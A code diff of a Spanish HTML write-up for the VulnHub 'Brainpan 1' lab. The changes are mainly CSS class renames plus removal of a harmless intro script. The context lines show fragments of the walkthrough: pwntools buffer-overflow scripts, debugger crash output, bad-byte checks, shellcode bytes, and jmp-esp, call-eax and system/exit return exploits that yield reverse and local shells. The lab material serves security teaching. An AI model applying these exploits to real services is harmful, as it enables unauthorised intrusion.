@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -206,7 +205,7 @@ ID           Response   Lines    Word       Chars       Payload
 <a href="/vulnhub/brainpan1/2.png" target="_blank"><div><p><img src="/vulnhub/brainpan1/2.png"></p></div></a>
 
 <p class="plain-text">Como es un archivo <code class="language-plaintext highlighter-rouge">.exe</code> podemos pasarlo a una máquina <code class="language-plaintext highlighter-rouge">windows</code> y ejecutarlo, al hacerlo solo nos dice que se pone en espera de conexiones por el puerto <code class="language-plaintext highlighter-rouge">9999</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\user\Desktop> </span><span class="am">.\brainpan.exe</span><span class="p">
 [+] initializing winsock...done.
 [+] server socket created.
@@ -273,7 +272,7 @@ _|_|_|    _|          _|_|_|  _|  _|    _|  _|_|_|      _|_|_|  _|    _|
 <a href="/vulnhub/brainpan1/12.png" target="_blank"><div><p><img src="/vulnhub/brainpan1/12.png"></p></div></a>
 
 <p class="plain-text">Iniciaremos por llenar con <code class="language-plaintext highlighter-rouge">A's</code> los <code class="language-plaintext highlighter-rouge">520</code> bytes que se reservaron antes de <code class="language-plaintext highlighter-rouge">ebp</code>, luego <code class="language-plaintext highlighter-rouge">4 B's</code> bytes que van a sobrescribir el valor de <code class="language-plaintext highlighter-rouge">ebp</code> en el <code class="language-plaintext highlighter-rouge">leave</code>, y luego <code class="language-plaintext highlighter-rouge">4 C's</code> que van a sobrescribir el return address, finalmente algunas <code class="language-plaintext highlighter-rouge">D's</code> para guardar en el stack.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote
 
@@ -294,7 +293,7 @@ shell.sendlineafter(</span><span class="no">b</span><span class="s">">> "</span>
 [</span><span class="az">*</span><span class="p">] Closed connection to 192.168.100.5 port 9999</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">g
 (243c.26c8): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -330,7 +329,7 @@ b'\x00\x01\x02\x03\x04\x05\x06\x07\x08\x09\x0a\x0b\x0c\x0d\x0e\x0f\x10\x11\x12\x
 </code></pre></div></div><br>
 
 <p class="plain-text">Modificaremos el script para que en el stack luego del return address se guarden los posibles badbytes, luego compararemos en el debugger si se alteraron los bytes.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote
 
@@ -349,7 +348,7 @@ shell.sendlineafter(</span><span class="no">b</span><span class="s">">> "</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Lo siguiente que haremos es comparar el array original con la dirección del <code class="language-plaintext highlighter-rouge">esp</code> actual, como resultado nos muestra que se corrompe después de <code class="language-plaintext highlighter-rouge">1</code> byte quiere decir que el <code class="language-plaintext highlighter-rouge">00</code> está corrompiendo el resto de caracteres que están delante de él.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (a70.3d54): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -371,12 +370,12 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00010286
 </code></pre></div></div><br>
 
 <p class="plain-text">Modificamos el script ahora con el nuevo <code class="language-plaintext highlighter-rouge">bytearray</code> que no incluye el caractér <code class="language-plaintext highlighter-rouge">0x00</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">badbytes </span><span class="o">= </span><span class="na">bytes</span><span class="p">(</span><span class="no">range</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="mi"> 256</span><span class="p">)).translate(</span><span class="mi">None</span><span class="p">, </span><span class="no">b</span><span class="s">"</span><span class="mi">\x00</span><span class="s">"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Enviamos y volvemos a comparar los bytes, podemos ver que todos los bytes se almacenaron correctamente en el programa por lo que no hay mas <code class="language-plaintext highlighter-rouge">badbytes</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">g
 ModLoad: 72d50000 72da4000   C:\WINDOWS\SysWOW64\mswsock.dll
 (57d4.4b18): Access violation - code c0000005 (first chance)
@@ -486,7 +485,7 @@ shellcode += b"\x60"</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestro exploit final llena con <code class="language-plaintext highlighter-rouge">524 A's</code> el espacio que existe antes de sobrescribir el return address que se sobrescribe con un gadget que ejecuta un <code class="language-plaintext highlighter-rouge">jmp esp</code> y al estar el shellcode que creamos en el stack cuando salta nos envía una revshell.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, p32
 
@@ -543,7 +542,7 @@ shell.sendlineafter(</span><span class="no">b</span><span class="s">">> "</span>
 Listening on 0.0.0.0 443</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\user\Desktop> </span><span class="am">.\brainpan.exe</span><span class="p">
 [+] initializing winsock...done.
 [+] server socket created.
@@ -572,7 +571,7 @@ C:\Windows\System32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora funciona y simplemente cambiamos la dirección ip de el apartado de <code class="language-plaintext highlighter-rouge">remote</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">shell </span><span class="o">=</span><span class="p"> remote(</span><span class="s">"192.168.100.2"</span><span class="p">, </span><span class="mi">9999</span><span class="p">)</span>
 </code></pre></div></div><br>
 
@@ -596,7 +595,7 @@ Z:\home\puck></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">No podemos hacer un simple <code class="language-plaintext highlighter-rouge">whoami</code>, sin embargo al mirar la estrucrura de los directorios en la <code class="language-plaintext highlighter-rouge">raíz</code> podemos ver que la estructura es la de un <code class="language-plaintext highlighter-rouge">Linux</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">Z:\home\puck> </span><span class="am">dir</span><span class="p"> Z:\
 Volume in drive Z has no label.
 Volume Serial Number is 0000-0000
@@ -631,7 +630,7 @@ Z:\home\puck></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Basta con ejecutar la ruta absoluta del binario <code class="language-plaintext highlighter-rouge">sh</code> para obtener una shell de <code class="language-plaintext highlighter-rouge">Linux</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">Z:\home\puck> </span><span class="am">/bin/sh</span><span class="p">
 sh: turning off NDELAY mode
 
@@ -667,7 +666,7 @@ shellcode += b"\x82\xbc\xd5\xa8\xc5\xbc\xe9\x32\xc6"</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Modificamos el script, lo ejecutamos y recibimos directamente una sh de Linux.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, p32
 
@@ -853,12 +852,12 @@ JMP Instructions
 </code></pre></div></div><br>
 
 <p class="plain-text">Cualquiera de las 2 direcciones para <code class="language-plaintext highlighter-rouge">call eax</code> es válida pero hay que pasarla a formato <code class="language-plaintext highlighter-rouge">little endian</code>, como no tenemos <code class="language-plaintext highlighter-rouge">pwntools</code> en la maquina crearemos una funcion llamada <code class="language-plaintext highlighter-rouge">p32</code> usando el propio atributo <code class="language-plaintext highlighter-rouge">.to_bytes()</code> para convertirla.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">p32 </span><span class="o">= lambda</span><span class="ra"> addr</span><span class="p">: addr.to_bytes(</span><span class="mi">4</span><span class="p">,</span><span class="s"> "little"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Iniciamos con un <a href="https://github.com/xchg2pwn/BinaryExploitation/blob/main/shellcode/bin_sh.asm">shellcode</a> el cual nos ejecutará una <code class="language-plaintext highlighter-rouge">/bin/sh</code>, rellenamos con <code class="language-plaintext highlighter-rouge">A's</code> hasta llegar al return address, en el ejecutaremos el <code class="language-plaintext highlighter-rouge">call eax</code> que llama al inicio del buffer, como en el inicio enviamos el shellcode se ejecutará y nos dará la shell.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">import</span><span class="p"> sys
 
@@ -930,7 +929,7 @@ Connection received on 192.168.100.2</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El exploit rellena con <code class="language-plaintext highlighter-rouge">A's</code> el offset hasta el return address, ahí llama a la función <code class="language-plaintext highlighter-rouge">system</code> y el primer dword del stack que pertenece al siguiente return address cuando termine <code class="language-plaintext highlighter-rouge">system</code> lo define como <code class="language-plaintext highlighter-rouge">exit</code>, luego como argumento para system que se encuentra en el segundo dword del stack envia la dirección de <code class="language-plaintext highlighter-rouge">/bin/sh</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">import</span><span class="p"> sys
 
